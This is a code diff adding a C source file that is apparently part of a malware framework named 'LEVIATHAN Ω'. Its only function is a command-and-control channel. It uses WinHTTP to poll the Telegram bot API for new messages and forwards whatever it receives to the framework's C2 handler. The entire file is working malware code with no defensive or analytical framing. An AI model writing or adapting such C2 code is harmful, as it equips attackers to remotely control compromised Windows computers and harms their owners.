@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — c2_channels/c2_telegram.c
+#include "../include/leviathan.h"
+void c2_telegram_fetch(void){HINTERNET h=WinHttpOpen(L"Leviathan/Omega",0,0,0,0);HINTERNET c=WinHttpConnect(h,L"api.telegram.org",443,0);HINTERNET r=WinHttpOpenRequest(c,L"GET",L"/botTOKEN/getUpdates?limit=1",0,0,0,WINHTTP_FLAG_SECURE);WinHttpSendRequest(r,0,0,0,0,0,0);WinHttpReceiveResponse(r,0);u8 b[8192];DWORD rd;WinHttpReadData(r,b,sizeof(b)-1,&rd);if(rd>0)lv_c2_send(b,rd);WinHttpCloseHandle(r);WinHttpCloseHandle(c);WinHttpCloseHandle(h);}
